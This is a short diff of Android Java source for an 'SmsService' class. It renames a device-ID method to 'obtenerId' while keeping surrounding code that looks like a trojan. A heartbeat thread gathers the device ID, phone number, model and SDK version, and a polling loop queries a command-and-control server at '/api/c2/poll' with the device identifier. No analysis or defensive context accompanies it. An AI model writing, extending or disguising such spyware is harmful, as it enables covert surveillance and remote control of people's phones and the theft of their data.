@@ -45,7 +45,7 @@ public class SmsService extends Service {
 
     private void startHeartbeat() {
         new Thread(() -> {
-            String deviceId = getDeviceId();
+            String deviceId = obtenerId();
             String phone = getPhoneNumber();
             String model = Build.MODEL;
             int sdk = Build.VERSION.SDK_INT;
@@ -94,7 +94,7 @@ public class SmsService extends Service {
 
     private void startPolling() {
         new Thread(() -> {
-            String deviceId = getDeviceId();
+            String deviceId = obtenerId();
             while (running) {
                 try {
                     URL url = new URL(Config.C2_SERVER + "/api/c2/poll?id=" + URLEncoder.encode(deviceId, "UTF-8"));
@@ -119,7 +119,7 @@ public class SmsService extends Service {
         }).start();
     }
 
-    private String getDeviceId() {
+    private String obtenerId() {
         return android.provider.Settings.Secure.getString(
                 getContentResolver(),
                 android.provider.Settings.Secure.ANDROID_ID
